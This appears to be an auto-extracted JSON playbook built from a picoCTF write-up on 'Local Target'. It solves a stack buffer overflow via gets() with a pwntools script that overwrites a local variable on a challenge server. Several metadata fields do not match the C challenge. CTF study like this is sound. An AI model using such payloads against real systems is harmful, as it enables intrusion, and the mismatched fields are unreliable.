@@ -1,0 +1,234 @@
+{
+  "id": "razeini-ctf-writeups-00a20fcec1a2",
+  "technique_id": "TECH-51518F275A4AD068",
+  "name": "Local Target",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF informational",
+  "difficulty": "medium",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    ".NET"
+  ],
+  "description": "The challenge provides a binary where the flag is printed only if a specific local variable (num) equals 65 (ASCII 'A'). Since the program initializes num to 64 and provides no explicit logic to modify it, the value must be overwritten via a stack buffer overflow.",
+  "concept": "Analyzing the source code (local-target.c) reveals the use of the unsafe gets() function: The target variable num resides directly after the input buffer on the stack. Overwriting too much data replaces num with multiple bytes (e.g., 0x41414141), making its value far larger than 65. The exact offset where num begins must be identified.",
+  "objective": "Reproduce the documented solution for Local Target and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Vulnerability Analysis",
+    "Mitigations & Binary Protections",
+    "Exploit Script (`solve.py`)",
+    "Exploit Script (`solve.py`) (command 2)"
+  ],
+  "flag_method": {
+    "method": "The write-up states: the flag is printed only if a specific local variable (`num`) equals `65` (ASCII `'A'`)",
+    "location": "solution text",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "Stack layout manipulation: variable layout on the stack allows adjacent variables to be selectively overwritten when bounds checking is absent.",
+    "Precise offset determination: overflowing a specific target variable requires finding the exact byte offset through dynamic pattern analysis (e.g., the alphabet technique) rather than random spamming.",
+    "Architecture and little-endianness: on x86_64 systems, multi-byte integers store the least significant byte first. Overwriting a single byte at the variable's starting memory address modifies only its lowest byte, enabling precise scalar variable manipulation.",
+    "Data Corruption vs. Control Flow Hijacking: Unlike exploits targeting the Saved Return Address (RIP/EIP) to redirect control flow, local variable manipulation targets runtime program state directly, avoiding triggers that might be caught by stack protection mechanisms."
+  ],
+  "source": {
+    "repository": "RazEini/ctf-writeups",
+    "url": "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/Local%20Target/README.md",
+    "author": "RazEini",
+    "license": "MIT",
+    "path": "picoCTF/Binary_Exploitation/Local Target/README.md",
+    "commit": "3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40",
+    "retrieved_at": "2026-11-25T16:42:04.856380+00:00",
+    "content_sha256": "0ba2f75922195fbf5cbfb1a9b8881c67287027942419137babb2e6b7ec61a7dc",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "b3d56d8a2691b4862374b9d9e7d1e59b10eead570b22672f2074b7fc0975c0de",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 3,
+      "passed": 3,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/Local%20Target/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/Local%20Target/README.md"
+  ],
+  "source_repository": "RazEini/ctf-writeups",
+  "author": "RazEini",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 3/3 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T16:42:04.856452+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Local Target",
+      "buffer_overflow",
+      "picoCTF informational"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "vulnerability-analysis",
+      "phase": "analysis",
+      "title": "Vulnerability Analysis",
+      "action": "Analyzing the source code (local-target.c) reveals the use of the unsafe gets() function: The target variable num resides directly after the input buffer on the stack. Overwriting too much data replaces num with multiple bytes (e.g., 0x41414141), making its value far larger than 65. The exact offset where num begins must be identified.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char input[16];\nint num = 64;\nprintf(\"Enter a string: \");\ngets(input);\nif (num == 65) {\n    print_flag();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "reveals the use of the unsafe gets() function: The target variable num resides directly after the input buffer on the stack.",
+      "next_step": "Mitigations & Binary Protections",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mitigations-binary-protections",
+      "phase": "analysis",
+      "title": "Mitigations & Binary Protections",
+      "action": "Offset Identification: Using a De Bruijn pattern in GDB (pattern create 50) or an alphabetical sequence (AAAABBBBCCCC...), inspecting the value of num after gets() confirmed that num is positioned exactly at offset 24 bytes from the start of input.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./local-target\ngef> checksec\n[+] checksec for './local-target'\nCanary        : ✘  # Stack Canary disabled -> Allows local variable and return address overwriting\nNX            : ✔  # Non-Executable stack (irrelevant, we only modify a local variable)\nPIE           : ✔  # PIE enabled (irrelevant, execution flow stays within normal binary logic)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit Script (`solve.py`)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n# Allows running locally ($ python3 solve.py LOCAL) or remotely ($ python3 solve.py)\nif args.LOCAL:\n    r = process('./local-target')\nelse:\n    r = remote('saturn.picoctf.net', 57920)\n\n# 24 bytes of padding + 'A' (65 in ASCII) to overwrite num\npayload = b'A' * 24 + b'A'\n\n# Send payload when prompted\nr.recvuntil(b'Enter a string: ')\nr.sendline(payload)\n\n# Receive and display the flag\nprint(r.recvall().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py-command-2",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`) (command 2)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Run against remote server\npython3 solve.py\n\n# Run locally\npython3 solve.py LOCAL",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "vulnerability-analysis",
+      "phase": "analysis",
+      "title": "Vulnerability Analysis",
+      "action": "Analyzing the source code (local-target.c) reveals the use of the unsafe gets() function: The target variable num resides directly after the input buffer on the stack. Overwriting too much data replaces num with multiple bytes (e.g., 0x41414141), making its value far larger than 65. The exact offset where num begins must be identified.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "char input[16];\nint num = 64;\nprintf(\"Enter a string: \");\ngets(input);\nif (num == 65) {\n    print_flag();\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "reveals the use of the unsafe gets() function: The target variable num resides directly after the input buffer on the stack.",
+      "next_step": "Mitigations & Binary Protections",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "mitigations-binary-protections",
+      "phase": "analysis",
+      "title": "Mitigations & Binary Protections",
+      "action": "Offset Identification: Using a De Bruijn pattern in GDB (pattern create 50) or an alphabetical sequence (AAAABBBBCCCC...), inspecting the value of num after gets() confirmed that num is positioned exactly at offset 24 bytes from the start of input.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./local-target\ngef> checksec\n[+] checksec for './local-target'\nCanary        : ✘  # Stack Canary disabled -> Allows local variable and return address overwriting\nNX            : ✔  # Non-Executable stack (irrelevant, we only modify a local variable)\nPIE           : ✔  # PIE enabled (irrelevant, execution flow stays within normal binary logic)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Exploit Script (`solve.py`)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n# Allows running locally ($ python3 solve.py LOCAL) or remotely ($ python3 solve.py)\nif args.LOCAL:\n    r = process('./local-target')\nelse:\n    r = remote('saturn.picoctf.net', 57920)\n\n# 24 bytes of padding + 'A' (65 in ASCII) to overwrite num\npayload = b'A' * 24 + b'A'\n\n# Send payload when prompted\nr.recvuntil(b'Enter a string: ')\nr.sendline(payload)\n\n# Receive and display the flag\nprint(r.recvall().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py-command-2",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`) (command 2)",
+      "action": "Perform the documented Exploit Script (`solve.py`) step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Run against remote server\npython3 solve.py\n\n# Run locally\npython3 solve.py LOCAL",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "checksec"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T16:42:05.044124+00:00",
+  "updated_at": "2026-11-25T16:42:05.044147+00:00"
+}
